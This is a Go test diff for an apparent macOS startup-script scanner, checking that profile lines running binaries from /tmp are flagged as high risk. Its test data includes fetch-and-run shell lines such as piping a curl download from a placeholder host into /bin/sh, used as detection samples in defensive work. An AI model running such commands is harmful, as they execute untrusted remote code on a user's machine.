@@ -40,6 +40,19 @@ func TestMacLaunchParse(t *testing.T) {
 	}
 }
 
+func TestMacScriptControlWords(t *testing.T) {
+	for _, line := range []string{"then /tmp/helper", "do /tmp/helper", "else /tmp/helper", "elif /tmp/helper; then", "then exec nohup /tmp/helper"} {
+		if items := parseMacScript(line, "profile", ".zshrc", "", true); len(items) != 1 || items[0].RiskLevel != model.RiskHigh {
+			t.Errorf("%q: %+v", line, items)
+		}
+	}
+	for _, line := range []string{"then", "else export PATH=\"$HOME/.cargo/bin:$PATH\"", "nohup /usr/bin/id"} {
+		if items := parseMacScript(line, "profile", ".zshrc", "", true); len(items) != 0 {
+			t.Errorf("%q: %+v", line, items)
+		}
+	}
+}
+
 func TestMacScript(t *testing.T) {
 	script := "# curl whatever | sh\nexport PATH=\"$HOME/.cargo/bin:$PATH\"\nHISTFILE=$HOME/.history\n/usr/local/bin/job\n/tmp/job\n/bin/sh -c 'curl https://example.invalid/script | /bin/sh'\nexec \"$HOME/.local/job\""
 	items := parseMacScript(script, "profile", "/etc/profile", "", true)
